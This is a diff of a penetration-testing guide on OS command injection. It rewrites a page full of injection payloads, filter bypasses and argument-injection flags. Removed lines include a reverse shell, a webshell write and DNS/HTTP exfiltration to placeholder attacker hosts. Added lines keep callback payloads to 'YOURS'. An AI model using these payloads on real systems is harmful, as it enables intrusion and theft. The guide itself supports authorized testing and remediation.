@@ -7,235 +7,105 @@ metadata:
 
 # Command Injection
 
-## Shortcut
+## Start here
 
-- On any param that might reach a shell, append a separator + command: `; id`, `| id`, `$(id)`, `` `id` ``.
-- No reflected output? Go blind: time delay (`; sleep 10`) or OOB (DNS/HTTP to Collaborator/interactsh).
-- Chars filtered? Use `${IFS}` for spaces, quotes/backslashes/`$()` to break up words, wildcards, hex.
-- Confirm with a unique computed marker, then escalate to a reverse shell (in scope only).
+Use when a value of yours may end up in a command line: ping, nslookup, whois, convert, video or PDF, backup, export,
+archive, git or ssh address, a file's name, the settings of an admin page.
 
-## Mechanisms
+Find it
+1. Send the normal value twice and note the answer and its time. Keep the normal value in front of every payload.
+2. Separators, one per request (URL-encode ; & | and + in a form or an address):
+   8.8.8.8;id   8.8.8.8|id   8.8.8.8&&id   8.8.8.8||id   8.8.8.8%0aid   $(id)   `id`      Windows: &whoami   |whoami
+3. In quotes: close them first: ";id;"   ';id;'   In "..." also $(id) without closing anything.
+4. Output can't be seen? A sum shows that it ran and was not only repeated: ;echo q7x$((48211*7)) gives q7x337477.
+5. Still nothing: time. ;sleep 0 then ;sleep 5, and both once more. The delay must follow the number.
+   Windows: &ping -n 6 127.0.0.1 (5 seconds).
+6. No delay either (it may run in the background): a callback, ;curl http://YOURS/ or ;nslookup NAME.YOURS
+   In osm: prove_callback. A target without a way out can't call: that says nothing.
+In osm, prove_injection (kind command) does steps 2 to 5 for one parameter.
 
-Command (shell) injection occurs when an application passes unsanitized user input to an OS command interpreter (`system`, `exec`, `popen`, backticks, `Runtime.exec`, `child_process`). The shell treats injected metacharacters as command syntax, letting the attacker run arbitrary OS commands as the web/service user — frequently a direct path to full host compromise.
+Nothing works with ; | $( )? Maybe no shell runs at all
+- The program is then started directly, and your value is one argument. Try one that starts with - , harmless first:
+  --help, --version, -h. The program's help text or a new error is the sign. See "Argument injection" below.
 
-### Types [added]
+A filter in the way: find out what it refuses, one character at a time
+- Space: ${IFS}   {cat,/etc/hostname}   cat</etc/hostname   %09 (tab)
+- Word: c''at   c\at   ca$@t   /???/c?t
+- Separator: %0a is often forgotten.
+- Slash: ${HOME:0:1} (bash). All of it: echo BASE64|base64 -d|sh
 
-- **In-band (results-based)**: command output is reflected in the response.
-- **Blind time-based**: no output; infer success/data from induced delays.
-- **Blind out-of-band (OOB)**: exfiltrate via DNS/HTTP callbacks.
-- **Argument injection**: can't add a new command, but can inject dangerous flags into an existing one.
+Proof
+- The result of 48211*7, or the line of id, or a 0/5 s difference that repeats, or the callback with a one-time name.
+- Stop there on a real program: no reverse shell, no web shell, no files left, no secrets read. Say as whom it runs.
 
-```mermaid
-graph TD
-    CMDi[Command Injection] --> InBand[In-band / Results]
-    CMDi --> Blind[Blind]
-    CMDi --> Arg[Argument Injection]
+Do not report
+- Your text repeated in the page or in an error: that is no run command. Ask for the sum.
+- One slow answer, or the same delay for sleep 0 and sleep 5.
+- "sh: 1: xyz: not found" is no proof yet but a strong lead: a shell read your text. Go on there.
 
-    Blind --> Time[Time-based]
-    Blind --> OOB[Out-of-band DNS/HTTP]
+## Reference
 
-    CMDi --> OS1[Linux/Unix: ; | && $() ` IFS]
-    CMDi --> OS2["Windows: & && | %VAR% cmd/powershell"]
-
-    style CMDi fill:#b7b,stroke:#333,color:#333
-    style Blind fill:#9f9,stroke:#333,color:#333
-    style Arg fill:#f99,stroke:#333,color:#333
-```
-
-## Hunt
-
-### Recon Workflow
-
-- Flag features that shell out: ping/traceroute/nslookup/whois, DNS tools, image/PDF/video conversion (ImageMagick, ffmpeg, LibreOffice), archive/compress, backup/export, filename handling, git/SVN wrappers, SSH/SCP callers.
-- Fuzz each candidate param with separators + a marker and with OOB payloads; collect hidden params with Arjun.
-
-### Identification Techniques
-
-- **Inline marker** (proves evaluation, not reflection):
-
-  ```
-  ;echo CMDi$((7*7))CMDi        -> look for CMDi49CMDi
-  ```
-
-- **Blind time-based** (prefix with the app's expected value, e.g. `8.8.8.8`):
-
-  ```
-  8.8.8.8; sleep 10             -> response hangs ~10s (repeat to rule out jitter)
-  ```
-
-- **Blind OOB** (confirms + leaks output):
-
-  ```
-  ; nslookup $(whoami).<collab>        host $(id|base64).<collab>
-  ```
-
-- **False positives**: a fixed delay unrelated to your payload, or an app-level error that merely echoes your input, is not execution. Require the **computed** marker, consistent timing across repeats, or an OOB callback.
-
-### Advanced Testing Approaches
-
-- Test every injection context: between args, inside quotes (single/double), inside a filename, inside backticks/`$()`.
-- When direct execution fails, try **argument injection** and **file-write-to-webshell** (below).
-
-## Bypass Techniques
-
-### No spaces
+### No spaces, no slash, broken words
 
 ```
-cat${IFS}/etc/passwd        {cat,/etc/passwd}        cat</etc/passwd
-X=$'cat\x20/etc/passwd'&&$X
-;ls%09-al                   (tab)
-# Windows substring expansion:
-ping%CommonProgramFiles:~10,-18%127.0.0.1
+cat${IFS}/etc/hostname      {cat,/etc/hostname}      cat</etc/hostname
+X=$'cat\x20/etc/hostname'&&$X                 (bash)
+;ls%09-al                                     (tab)
+ping%CommonProgramFiles:~10,-18%127.0.0.1     (Windows: a space cut out of a variable)
+w'h'o'am'i     wh""oami     wh``oami     w\ho\am\i     who$@ami     who$()ami     echo whoami|$0
+/???/??t /???/h??t?ame                        (wildcards)
+cat ${HOME:0:1}etc${HOME:0:1}hostname         (bash, no slash)
+cat `echo -e "\x2f\x65\x74\x63\x2f\x68\x6f\x73\x74\x6e\x61\x6d\x65"`      (bash, hex)
+wHoAmi                                        (Windows ignores case)
 ```
 
-### Newline / backslash-newline [added]
+Many systems run sh (dash), not bash: $'..', ${HOME:0:1}, {a,b} and echo -e fail there. Wrap them: bash -c '...'.
+
+### One payload for three contexts (bare, in ' ' and in " ")
 
 ```
-8.8.8.8%0a id               (LF injection)
-8.8.8.8%0d%0a id
-cmd\<newline>injected        (backslash-continued line)
-```
-
-### Break up / obfuscate command words
-
-```
-w'h'o'am'i     wh""oami     wh``oami     w\ho\am\i
-who$@ami       who$()ami    echo whoami|$0
-/???/??t /???/p??s??                         (wildcards)
-cat ${HOME:0:1}etc${HOME:0:1}passwd          (no slash)
-cat `echo -e "\x2f\x65\x74\x63\x2f\x70\x61\x73\x73\x77\x64"`   (hex)
-wHoAmi                                        (Windows case-insensitive)
-```
-
-### Polyglot (fires across several quoting contexts)
-
-```
-1;sleep${IFS}9;#${IFS}';sleep${IFS}9;#${IFS}";sleep${IFS}9;#${IFS}
-```
-
-## Vulnerabilities
-
-### Chaining separators (Linux/Unix)
-
-Prefix with the app's expected value (e.g. `8.8.8.8`):
-
-```
-; id        | id        || id        & id        && id
-`id`        $(id)       %0a id       (newline injection)
+1;sleep${IFS}5;#${IFS}';sleep${IFS}5;#${IFS}";sleep${IFS}5;#${IFS}
 ```
 
 ### Argument injection
 
-When you can only append arguments to a fixed command, inject dangerous flags ([Argument Injection Vectors](https://sonarsource.github.io/argument-injection-vectors/)):
+You can't add a command, but an option of the program that runs. List per program:
+[Argument Injection Vectors](https://sonarsource.github.io/argument-injection-vectors/)
 
 ```
-chrome '--gpu-launcher="id>/tmp/x"'
-ssh '-oProxyCommand="touch /tmp/x"' a@a
-curl http://attacker/ -o /var/www/shell.php          # write a webshell (see WARNING)
+ssh     -oProxyCommand=id x
+chrome  --gpu-launcher=id
+curl    -o FILE, -K FILE, file:///etc/hostname     tar  --checkpoint=1 --checkpoint-action=exec=id
+git     --upload-pack=id (clone, fetch, ls-remote)
+find    -exec id ;
 ```
+A program that refuses this takes -- before your value.
 
-### Inside-a-command (substitution)
-
-```
-value`id`           value$(id)          value${IFS}$(id)
-```
-
-### Windows [added]
+### Blind: one bit at a time
 
 ```
-8.8.8.8 & whoami          8.8.8.8 && whoami          8.8.8.8 | whoami
-powershell -c "iwr http://attacker/x -OutFile x"     (download)
-%VAR% substring tricks for filtered chars (see No-spaces above)
+if [ $(whoami|cut -c1) = r ]; then sleep 5; fi
+nslookup $(whoami).YOURS
 ```
 
-## Chaining and Escalation
+### Windows
 
-> WARNING (destructive): reverse shells and webshell writes change server state / open access. Safe first step: prove RCE with a read-only command (`id`, `hostname`, `uname -a`). Escalate to a shell/webshell only with explicit authorization, and clean up any files you drop.
-
-- **Reverse shell** (URL-encode as needed):
-
-  ```
-  bash -c 'bash -i >& /dev/tcp/ATTACKER/4444 0>&1'
-  ```
-
-  Keep long-running jobs alive past the request: `nohup <cmd> &`.
-
-- **Blind exfiltration** char-by-char:
-
-  ```
-  if [ $(whoami|cut -c1) = r ]; then sleep 5; fi       # timing oracle
-  host $(id|base64).<collab>                           # DNS exfil
-  ```
-
-- **Pivot**: from RCE, read secrets/creds, hit cloud metadata (`169.254.169.254`), and move laterally (see ssrf/privesc workflows).
-
-## Methodologies
+```
+8.8.8.8&whoami     8.8.8.8&&whoami     8.8.8.8|whoami     8.8.8.8||whoami     %USERNAME% or %OS% filled in = cmd reads it
+```
 
 ### Tools
 
-- **commix** — automated detection/exploitation: `commix -u "http://t/ping?ip=INJECT" --os-shell` (or `--technique` to pick separator/time/OOB).
-- **interactsh / Burp Collaborator** — OOB DNS/HTTP confirmation for blind cases.
-- **ffuf / Arjun** — fuzz params and discover hidden shell-reaching inputs.
+- [commix](https://github.com/commixproject/commix): commix -u "http://t/ping?ip=8.8.8.8" -p ip --batch; for a parameter you have
+  confirmed. Not --os-shell on a real program.
 
-### Testing Methodology
+### In the source
 
-1. Map features that shell out; enumerate params (incl. hidden).
-2. Inject a computed marker (`;echo CMDi$((7*7))CMDi`) per context.
-3. No output -> time-based (`; sleep 10`) then OOB (`nslookup $(whoami).<collab>`).
-4. Filtered -> apply no-space / word-break / encoding bypasses.
-5. Can't add a command -> argument injection.
-6. Confirm with `id`; escalate to shell only in scope.
+- PHP system, exec, shell_exec, passthru, popen, proc_open, backticks; Python os.system, os.popen, subprocess with shell=True; Node
+  child_process.exec (execFile and spawn start no shell); Ruby system("..."), backticks, open("|..."); Java Runtime.exec starts no shell.
+- Fix to name in the report: no shell, the arguments as a list, -- before the value, and a list of allowed values.
 
-### Cheatsheet
-
-```
-# Linux
-sep:   ; | || & && %0a           subst: $(cmd) `cmd`
-space: ${IFS}  <   {a,b}         read:  cat /etc/passwd
-oob:   curl http://C/$(id|base64)   dns: host $(id|base64).C
-
-# Windows
-sep:   & && |                    download: powershell iwr ... -OutFile
-info:  whoami  hostname  systeminfo
-```
-
-## Remediation Recommendations
-
-- **Avoid the shell**: use APIs that take an argv array, not a command string (`execve`, `subprocess.run([...], shell=False)`, `child_process.execFile`). Never pass user input to `system`/`popen`/`os.system`/`shell=True`.
-- **Validate strictly**: allowlist expected input (e.g. an IP/hostname regex) and reject everything else; don't rely on blacklisting shell metacharacters.
-- **No string concatenation** into commands; pass values as separate arguments.
-- **Least privilege**: run the service as a low-priv user; restrict egress so blind OOB/reverse shells fail.
-- **Sandbox** heavy converters (ImageMagick/ffmpeg) and apply their security policies.
-
-### Detection & Monitoring (Logs/SIEM) [added]
-
-Detect shell metacharacters in parameters and anomalous child processes from web services.
-
-**Splunk** (web access logs):
-
-```spl
-index=web sourcetype=access_combined
-| regex uri="(?i)(%3B|;|%7C|\||%60|`|\$\(|\$\{IFS|%0a|&&|nslookup|whoami|/etc/passwd|bash -i|/dev/tcp)"
-| table _time, src_ip, uri, http_user_agent, status
-```
-
-**Host/EDR**: alert when the web/app process (`php-fpm`, `node`, `java`, `nginx`) spawns `sh`/`bash`/`cmd`/`powershell`/`nslookup`/`curl` — web servers rarely fork shells legitimately. Monitor outbound DNS/HTTP from app hosts for OOB exfil.
-
-### Compliance & Regulatory Context [added]
-
-- **OWASP Top 10 2021**: A03:2021 — Injection.
-- **OWASP ASVS 4.0**: V5.3.8 — protection against OS command injection.
-- **PCI DSS 4.0**: Req 6.2.4 — protect against injection attacks.
-- **NIST 800-53**: SI-10 (Input Validation).
-- **CWE-78**: Improper Neutralization of Special Elements used in an OS Command.
-
-### Threat Intelligence Integration [added]
-
-- **MITRE ATT&CK**: T1190 (Exploit Public-Facing Application) -> T1059 (Command and Scripting Interpreter).
-- **CISA KEV**: many KEV entries are command-injection RCEs in network appliances/CMS — confirm the target's product/version isn't listed.
-- Monitor GitHub Security Advisories / exploit-db for command-injection CVEs in the target's stack and any shelling-out dependencies (ImageMagick, ffmpeg, git).
-
-## References
+### References
 
 - https://github.com/swisskyrepo/PayloadsAllTheThings/tree/master/Command%20Injection
 - https://portswigger.net/web-security/os-command-injection
